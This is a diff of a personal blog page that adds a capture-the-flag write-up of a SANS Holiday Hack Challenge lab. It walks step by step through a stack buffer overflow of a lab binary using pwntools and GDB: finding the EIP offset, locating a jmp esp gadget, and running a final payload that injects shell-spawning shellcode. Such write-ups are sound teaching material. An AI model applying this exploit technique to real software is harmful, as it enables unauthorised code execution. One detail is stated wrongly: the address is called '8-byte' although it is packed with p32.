@@ -15,18 +15,18 @@
 <meta name="generator" content="Jekyll v4.4.1">
 <meta property="og:title" content="Buffer Overflow">
 <meta property="og:locale" content="en_US">
-<meta name="description" content="Portfolio website of Zoi Goebel, a cybersecurity enthusiast and web developer.">
-<meta name="twitter:description" property="og:description" content="Portfolio website of Zoi Goebel, a cybersecurity enthusiast and web developer.">
+<meta name="description" content="Introduction Challenge: The binary from Reversing Introduction, in an in-browser exploit workbench. Take control of its execution and get a shell. Opens after Reversing Introduction.">
+<meta name="twitter:description" property="og:description" content="Introduction Challenge: The binary from Reversing Introduction, in an in-browser exploit workbench. Take control of its execution and get a shell. Opens after Reversing Introduction.">
 <link rel="canonical" href="http://localhost:4000/Professional%20Projects/SANS%20Holiday%20Hack%20Challenge%202026/Buffer%20Overflow.html">
 <meta property="og:url" content="http://localhost:4000/Professional%20Projects/SANS%20Holiday%20Hack%20Challenge%202026/Buffer%20Overflow.html">
 <meta property="og:site_name" content="zoigoebel.com">
 <meta property="og:type" content="article">
-<meta property="article:published_time" content="2026-12-13T00:00:00-06:00">
-<meta property="article:modified_time" content="2026-12-13T00:00:00-06:00">
+<meta property="article:published_time" content="2026-12-15T00:00:00-06:00">
+<meta property="article:modified_time" content="2026-12-15T00:00:00-06:00">
 <meta name="twitter:card" content="summary">
 <meta name="twitter:title" content="Buffer Overflow">
 <script type="application/ld+json">
-{"@context":"https://schema.org","@type":"BlogPosting","dateModified":"2026-12-13T00:00:00-06:00","datePublished":"2026-12-13T00:00:00-06:00","description":"Portfolio website of Zoi Goebel, a cybersecurity enthusiast and web developer.","headline":"Buffer Overflow","mainEntityOfPage":{"@type":"WebPage","@id":"http://localhost:4000/Professional%20Projects/SANS%20Holiday%20Hack%20Challenge%202026/Buffer%20Overflow.html"},"url":"http://localhost:4000/Professional%20Projects/SANS%20Holiday%20Hack%20Challenge%202026/Buffer%20Overflow.html"}</script>
+{"@context":"https://schema.org","@type":"BlogPosting","dateModified":"2026-12-15T00:00:00-06:00","datePublished":"2026-12-15T00:00:00-06:00","description":"Introduction Challenge: The binary from Reversing Introduction, in an in-browser exploit workbench. Take control of its execution and get a shell. Opens after Reversing Introduction.","headline":"Buffer Overflow","mainEntityOfPage":{"@type":"WebPage","@id":"http://localhost:4000/Professional%20Projects/SANS%20Holiday%20Hack%20Challenge%202026/Buffer%20Overflow.html"},"url":"http://localhost:4000/Professional%20Projects/SANS%20Holiday%20Hack%20Challenge%202026/Buffer%20Overflow.html"}</script>
 <!-- End Jekyll SEO tag -->
 
 
@@ -91,16 +91,10 @@
 
             
                 <style>
-                    .thumbnail {
-                        aspect-ratio: auto !important;
-                    }
-                    .transbox {
-                        transform: none;
-                        position: relative;
-                        margin: auto;
-                        left: 0;
-                        top: 0;
-                    }
+                        .thumbnail {
+                            background-image: url("/assets/img/thumbnail/GDB_Archer_Fish_by_Andreas_Arnez.svg.webp");
+                        }
+                    
                 </style>
             
         
@@ -359,7 +353,7 @@
                 <span class="info-box">
                     <svg xmlns="http://www.w3.org/2000/svg" viewbox="0 0 448 512"><path d="M152 24c0-13.3-10.7-24-24-24s-24 10.7-24 24V64H64C28.7 64 0 92.7 0 128v16 48V448c0 35.3 28.7 64 64 64H384c35.3 0 64-28.7 64-64V192 144 128c0-35.3-28.7-64-64-64H344V24c0-13.3-10.7-24-24-24s-24 10.7-24 24V64H152V24zM48 192h80v56H48V192zm0 104h80v64H48V296zm128 0h96v64H176V296zm144 0h80v64H320V296zm80-48H320V192h80v56zm0 160v40c0 8.8-7.2 16-16 16H320V408h80zm-128 0v56H176V408h96zm-144 0v56H64c-8.8 0-16-7.2-16-16V408h80zM272 248H176V192h96v56z"></path></svg>
                     <span>
-                            2026-12-13
+                            2026-12-15
                         
                     </span>
                 </span>
@@ -377,9 +371,240 @@
         </div>
     </div>
 </div>
-<div class="tag-box"></div>
+<div class="tag-box">
+<span class="tag theme-0" contentid="buffer overflow">
+            buffer overflow
+        </span><span class="tag theme-1" contentid="gdb">
+            gdb
+        </span><span class="tag theme-2" contentid="pwntools">
+            pwntools
+        </span><span class="tag theme-0" contentid="assembly">
+            assembly
+        </span>
+</div>
 <main>
-    
+    <h1 id="introduction">Introduction</h1>
+<hr>
+<p><strong>Challenge: The binary from Reversing Introduction, in an in-browser exploit workbench. Take control of its execution and get a shell. Opens after Reversing Introduction.</strong></p>
+
+<h1 id="learning-platform--tools">Learning Platform / Tools</h1>
+<hr>
+<p>Similar to the <a href="https://zoigoebel.com/Professional%20Projects/SANS%20Holiday%20Hack%20Challenge%202026/Reversing%20Introduction">Reversing Introduction</a>, we are presented with an interactive platform that gives us access to the following tools and pwntools reference guide:</p>
+
+<p><img src="/assets/img/SANS%20Holiday%20Hack%20Challenge%202026/buffertools.png" alt="tools" title="Buffer learning platform tools" loading="lazy"><br>
+<img src="/assets/img/SANS%20Holiday%20Hack%20Challenge%202026/pwntoolsreference.png" alt="reference" title="pwntools reference guide" loading="lazy"></p>
+
+<p>Clicking on the “Exploit Editor” tab, we are presented with an online code editor to create a pwntools script:<br>
+<img src="/assets/img/SANS%20Holiday%20Hack%20Challenge%202026/onlinecodeeditorbuffer.png" alt="code" title="Online code editor" loading="lazy"></p>
+
+<p><strong>pwntools</strong> is a CTF framework and exploit development library written in Python. You can find additional documentation <a href="https://docs.pwntools.com/en/stable/">here</a>.</p>
+
+<h1 id="solutions">Solutions</h1>
+<hr>
+<h3 id="step-1-identify-architecture">Step 1: Identify Architecture</h3>
+<p><em>Before we can exploit a binary, we need to understand what it is to set the correct context. Let’s start by identifying the architecture of the binary. The binary in question is at /opt/target_binary. Use the code snippet below in the Exploit tab to load the binary with pwntools and print its architecture.</em></p>
+
+<p>We can find the code snippet below Step 1:<br>
+<img src="/assets/img/SANS%20Holiday%20Hack%20Challenge%202026/codesnippet.png" alt="codesnippet" title="code snippet" loading="lazy"></p>
+
+<p>Lets break this down:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code># import all objects/functions from the pwn module
+from pwn import *
+
+# ELF() loads an executable and link format (elf) binary and prints a summary of its architecture 
+# and security mitgations
+elf = ELF('/opt/target_binary')
+
+</code></pre></div></div>
+
+<p>This is the output after clicking “Run Exploit”:<br>
+<img src="/assets/img/SANS%20Holiday%20Hack%20Challenge%202026/elf.png" alt="elf" title="ELF output" loading="lazy"></p>
+
+<p>The ‘ELF’ function prints out a summary of the architecture of the binary, i38-32-little. The <strong>binary architecture</strong> defines how data is represented, stored, and processed.</p>
+
+<p>Running the code will complete this step.</p>
+
+<h3 id="step-2-connect-to-the-binary">Step 2: Connect to the Binary</h3>
+<p><em>Let’s start by running the binary and seeing what it outputs. Write a pwntools script in the Exploit tab that starts the process and receives its initial output. Click Run in the Exploit tab to execute your script. What program does this binary claim to be?</em></p>
+
+<p>They provide this code snippet as well:<br>
+<img src="/assets/img/SANS%20Holiday%20Hack%20Challenge%202026/processcode.png" alt="process" loading="lazy"></p>
+
+<p>This is the code we have so far:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code># import all objects/functions from the pwn module
+from pwn import *
+
+# ELF() loads an executable and link format (elf) binary and prints a summary of its architecture 
+# and security mitgations
+elf = ELF('/opt/target_binary')
+
+# Start the process and assign it to variable p
+p = process('/opt/target_binary')
+
+# recvall will read and return the remaining bytes from the process until end of file (EOF) is reached
+print(p.recvall(timeout=2).decode())
+</code></pre></div></div>
+
+<p>Using the code snippet they provided we are able to start the process and receive the following output:<br>
+<img src="/assets/img/SANS%20Holiday%20Hack%20Challenge%202026/processoutput.png" alt="processoutput" title="Output of the process" loading="lazy"></p>
+
+<p>It appears to be a hardware diagnostic program.</p>
+
+<h3 id="step-3-navigate-to-the-vulnerable-function">Step 3: Navigate to the Vulnerable Function</h3>
+<p><em>The binary has a hidden debug menu. The input check is: (user_input % 42) == 0, so sending 42 unlocks the debug menu. From there, option 2 takes you to the vulnerable func_block_verification function. Use sendline(b’‘)to send input to the process to navigate through the menu.</em></p>
+
+<p>Using the pwntools reference guide and the information given in the prompt we are able to add the following to our code:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>p.sendline(b'42')
+</code></pre></div></div>
+<p>This will send the number 42 to the process followed by a newline. The <strong>b</strong> marks ‘42’ as bytes rather than python string, which is what ‘sendline’ expects. We place this before the print function as input comes before output. This grants us access to the debug menu:</p>
+
+<p><img src="/assets/img/SANS%20Holiday%20Hack%20Challenge%202026/debugscreenbuffer.png" alt="debug" title="Debug menu" loading="lazy"></p>
+
+<h3 id="step-4-crash-the-binary">Step 4: Crash the Binary!</h3>
+<p><em>The binary is vulnerable to a stack buffer overflow. Time to overflow the buffer and cause a segmentation fault. The source buffer allows 512 bytes of user input, but the destination buffer inside func_block_verification is only 128 bytes, but strcpy will copy everything you give it. Send 200 ‘A’ bytes and watch it crash. Look for “Segmentation fault” in the exploit output. That means you’ve overwritten the saved return address on the stack!</em></p>
+
+<p>Before we begin, we need to understand what exactly <strong>stack buffer overflow</strong> is. I will be referencing Wikipedia’s <a href="https://en.wikipedia.org/wiki/Stack_buffer_overflow">Stack buffer overflow</a> page.</p>
+
+<p>Firstly, a <strong>stack</strong> is used for static memory allocation. Programs will store the local variables and return addresses on the stack. The stack is normally allocated near the high-address (top) end of address space and will grow downwards. Memory addresses are references to specific physical memory locations. Stacks function on the principle of last in, first out (LIFO). Here is an example of a stack that uses strcpy (much like the one in our binary) before any data is copied:<br>
+<img src="/assets/img/SANS%20Holiday%20Hack%20Challenge%202026/Stack_Overflow_2.png" alt="Stack" title="Normal stack" loading="lazy"></p>
+
+<p>Memory is not allocated dynamically on the stack, meaning that when we declare a variable, like c[12] in the image above, the program only allocates the fixed space we indicated. So, what happens when we provide more data than allocated?</p>
+
+<p><img src="/assets/img/SANS%20Holiday%20Hack%20Challenge%202026/Stack_Overflow_4.png" alt="Stack4" title="Stack Overflow" loading="lazy"></p>
+
+<p>The data will overwrite local stack data, and in this case that includes the return pointer. If we can overwrite the return pointer, we can cause the program to jump to an address of our choosing to start executing instructions.</p>
+
+<p>Returning to our challenge, if we remember from the Reversing Introduction the vulnerability is located in the debug menu’s block verification option due to the strcpy(). So we will add the following to our code:</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>from pwn import *
+elf = ELF('/opt/target_binary')
+p = process('/opt/target_binary')
+
+# 200 A bytes
+payload = b'A' * 200
+
+p.sendline(b'42')
+# Choosing Block Verification
+p.sendline(b'2')
+
+# Execute the payload
+p.sendline(payload)
+
+print(p.recvall(timeout=2).decode())
+</code></pre></div></div>
+<p>And, we can see that we caused a segfault, which occurs when a program tries to read/write/run code in a memory location it doesn’t have access to, in the output:<br>
+<img src="/assets/img/SANS%20Holiday%20Hack%20Challenge%202026/segfault.png" alt="segfault" title="Segmentation fault output" loading="lazy"></p>
+
+<h3 id="step-5-attach-gdb-to-see-the-registers">Step 5: Attach GDB to See the Registers</h3>
+<p><em>Now confirming the vulnerability, we need to find the exact offset to EIP (the instruction pointer) so we can control it precisely. This is where GDB comes in. Add gdb.attach(p) to your script before sending the payload. The platform will intercept this call and run GDB in batch mode, capturing register state at the crash. A GDB Output panel will appear on the right showing the results. Look at the GDB Output panel. What value is stored in the eip register when it crashes?</em></p>
+
+<p>Another name for the return pointer is <strong>EIP</strong>, or the extended instruction pointer. The <strong>EIP</strong> is a CPU register that holds the memory address of the next instruction to be executed. CPU registers also sit near the top of the memory hierarchy and are built directly into the CPU. Using the <strong>GNU Debugger (GDB)</strong>, we can inspect variables and memory when a program crashes. So, to find the location of the EIP pointer in memory we can use GDB to view the memory address of the EIP when the program crashes.</p>
+
+<p>Here is our new code that implements GDB:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>from pwn import *
+elf = ELF('/opt/target_binary')
+p = process('/opt/target_binary')
+# Attaches GDB to the process
+gdb.attach(p)
+
+payload = b'A' * 200
+
+p.sendline(b'42')
+p.sendline(b'2')
+p.sendline(payload)
+
+print(p.recvall(timeout=2).decode())
+</code></pre></div></div>
+<p>We can now see the “GDB Output” window below our “Exploit Output” window, and can see the memory addresses of several different registers:<br>
+<img src="/assets/img/SANS%20Holiday%20Hack%20Challenge%202026/GDBoutput1.png" alt="GDB" title="GDB output after payload" loading="lazy"></p>
+
+<p>The value of EIP in my example is <strong>0x41414141</strong>.</p>
+
+<h3 id="step-6-find-the-exact-offset-to-eip">Step 6: Find the Exact Offset to EIP</h3>
+<p><em>Instead of ‘A’ * 200, use pwntools’ cyclic(200) to generate a unique De Bruijn pattern. Each 4-byte sequence in the pattern is unique, so you can identify exactly which bytes landed in EIP. In the GDB panel, note the value in eip (the fault address the CPU tried to jump to). Then compute: cyclic_find(0x&lt;value_in_eip&gt;). What is the offset? (enter just the number)</em></p>
+
+<p>As explained in the prompt for this step, we can use ‘cyclic’ to generate a pattern where each 4-byte sequence is unique, allowing us to identify which bytes were assigned to the EIP register. The ‘cyclic_find’ function will calculate the offset (or amount of bytes) to reach the EIP address.</p>
+
+<p>Here is the code block to find the offset:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>from pwn import *
+elf = ELF('/opt/target_binary')
+p = process('/opt/target_binary')
+gdb.attach(p)
+
+# Replace with the cyclic function
+payload = cyclic(200)
+
+p.sendline(b'42')
+p.sendline(b'2')
+p.sendline(payload)
+
+print(p.recvall(timeout=2).decode())
+</code></pre></div></div>
+
+<p>The value assigned to EIP was <strong>0x6261616b</strong>, and after computing print(cyclic_find(0x6261616b)) we find that the offset is <strong>140</strong>.</p>
+
+<h3 id="step-7-find-the-exact-offset-to-esp">Step 7: Find the Exact Offset to ESP</h3>
+<p><em>We need to put our payload somewhere in memory and then jump to it. A common technique is to jump to the stack, where our input is. To do that, we need to find the offset to ESP (the stack pointer) at the time of the crash. Use the same cyclic pattern and GDB output to find the value in ESP and compute the offset with cyclic_find(). What is the offset to ESP? (enter just the number)</em></p>
+
+<p>The extended stack pointer (ESP) holds the memory address of the current top of the stack. When the vulnerable function strcpy finishes, it prepares to return to its caller. The CPU then executes the function epilogue which is a sequence of <strong>assembly</strong> instructions that cleans up the stack frame, restores saved <strong>registers</strong>, and returns control to the caller.</p>
+
+<p>It commonly looks something like this:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code># Frees local stack space and points ESP to the base of the current stack frame (EBP)
+mov esp, ebp
+# Restore caller's saved frame pointer by poping the 4 bytes of saved EBP off the stack and adds 4 bytes to ESP.
+# ESP now points at the saved return address.   
+pop ebp
+# Pop return address into EIP and adds 4 bytes to ESP again.         
+ret            
+</code></pre></div></div>
+
+<p>Which means that after the vulnerable function finishes, our ESP points to the memory address that follows the overwritten return address.</p>
+
+<p>However, it is much easier to use GDB and the cyclic function to see what the offset to ESP is. Using the same output from earlier, the value assigned to ESP was <strong>0x6261616c</strong>, which is <strong>144</strong>. Be careful as ESP is a stack pointer, which means that it holds memory address on the stack, and not the actual bytes that cyclic produces itself. In order to find the bytes that cyclic produced, we need to take a look at the “Stack Dump” produced by GDB and view the line that matches the stored memory address from ESP.<br>
+<img src="/assets/img/SANS%20Holiday%20Hack%20Challenge%202026/stackdump.png" alt="stackdump" title="Stack Dump" loading="lazy"></p>
+
+<h3 id="step-8-control-eip--own-the-return-address">Step 8: Control EIP – Own the Return Address</h3>
+<p><em>Controlling EIP means you control where the program will jump after the function returns. This is the core of stack-based exploitation. Now that you know the offset is 140 bytes, you can craft a payload that puts a controlled value directly into EIP. However we need an instruction pointer value to jump to. Find a useful address in the binary that instructs the CPU to jump to the stack (where your payload is). The func_trampoline function has a jmp esp instruction, which is perfect for this. Find its address and submit it as the answer.</em></p>
+
+<p>The <strong>jmp esp</strong> instruction commands the program to transfer execution control to the memory address currently stored in the ESP register, so we want to overwrite our EIP/return pointer with a memory address that points to this instruction.</p>
+
+<p>Using the ELF() from earlier, we are able to search through the binary using the following code:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>from pwn import *
+elf = ELF('/opt/target_binary')
+
+jmp_esp = next(elf.search(asm('jmp esp')))
+print(jmp_esp)
+</code></pre></div></div>
+<p>asm() converts assembly code into raw bytes based on the binary architecture. elf.search() will then search the loaded binary for the specified bytes, and returns a Python generator of the memory addresses of where they appear. next() will then pull the first matching string from the generator. We receive the value of <strong>134517280</strong>, which we will need to convert to hexadecimal. We end up with <strong>0x8049220</strong>.</p>
+
+<h3 id="step-9-craft-a-final-exploit-payload">Step 9: Craft a Final Exploit Payload</h3>
+<p><em>Now that you know the offset to EIP and have a useful gadget address, craft a final payload that overwrites EIP with the address of jmp esp and then places some shellcode on the stack after it. Use pwntools’ asm(shellcraft.sh()) to generate your shellcode. Remember to add p.interactive() at the end of your script when you run your final exploit. If it runs it should spawn a shell (you’ll see a new prompt in the output).</em></p>
+
+<p>So, the offset to the EIP is 140 bytes. We will add 140 As to the beginning of our payload, followed by the address of jmp esp packed as an 8-byte little-endian to match the architecture of the binary, which will overwrite the EIP pointer. Following this, we will overwrite the ESP pointer with pwntools’ asm(shellcraft.sh()) as the ESP pointer offset is 144. Here is the final code block:</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>from pwn import *
+elf = ELF('/opt/target_binary')
+p = process('/opt/target_binary')
+
+gdb.attach(p)
+
+payload = (b'A' * 140) + p32(0x8049220) + asm(shellcraft.sh())
+
+p.sendline(b'42')
+p.sendline(b'2')
+p.sendline(payload)
+
+p.interactive()
+</code></pre></div></div>
+
+<p>And with that we have gained shell access:<br>
+<img src="/assets/img/SANS%20Holiday%20Hack%20Challenge%202026/shellaccess.png" alt="shell" title="Shell Access Flag" loading="lazy"></p>
+
+<p style="text-align: center;"><strong>Thanks for reading!</strong></p>
+
+<p>Thumbnail:<br>
+Original:  Jamie Guinan<br>
+Vectorization:  Andreas Arnez, CC BY-SA 3.0 US, via Wikimedia Commons</p>
 
     <!-- see https://giscus.app/ -->
     <div class="giscus" id="giscus" style="margin: 4rem auto;"></div>
@@ -579,17 +804,6 @@
     
 
         posts.push({
-            'title'    : "Buffer Overflow",
-            'path'     : "Professional Projects > SANS Holiday Hack Challenge 2026",
-            'type'     : "post",
-            'tags'     : "",
-            'url'      : "/Professional%20Projects/SANS%20Holiday%20Hack%20Challenge%202026/Buffer%20Overflow.html",
-            'image'    : "/assets/img/thumbnail/empty.jpg",
-            'date'     : "2026-12-13"
-        });
-    
-
-        posts.push({
             'title'    : "Reversing Introduction | Ghidra",
             'path'     : "Professional Projects > SANS Holiday Hack Challenge 2026",
             'type'     : "post",
@@ -597,6 +811,17 @@
             'url'      : "/Professional%20Projects/SANS%20Holiday%20Hack%20Challenge%202026/Reversing%20Introduction.html",
             'image'    : "/assets/img/SANS Holiday Hack Challenge 2026/ghidra.webp",
             'date'     : "2026-12-14"
+        });
+    
+
+        posts.push({
+            'title'    : "Buffer Overflow",
+            'path'     : "Professional Projects > SANS Holiday Hack Challenge 2026",
+            'type'     : "post",
+            'tags'     : "buffer overflow, gdb, pwntools, assembly",
+            'url'      : "/Professional%20Projects/SANS%20Holiday%20Hack%20Challenge%202026/Buffer%20Overflow.html",
+            'image'    : "/assets/img/thumbnail/GDB_Archer_Fish_by_Andreas_Arnez.svg.webp",
+            'date'     : "2026-12-15"
         });
     
 
